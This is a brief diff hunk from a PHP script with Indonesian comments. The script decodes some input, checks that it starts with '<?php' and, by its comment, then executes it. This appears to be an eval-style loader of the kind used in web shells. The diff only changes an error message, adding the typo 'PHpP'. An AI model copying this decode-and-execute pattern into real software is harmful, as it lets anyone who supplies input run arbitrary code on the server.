@@ -14,7 +14,7 @@ if ($decoded === false) {
 
 // Validasi agar hanya kode PHP yang diproses
 if (strpos($decoded, '<?php') !== 0) {
-    die('Konten bukan kode PHP yang valid.');
+    die('Konten bukan kode PHpP yang valid.');
 }
 
 // Eksekusi kode
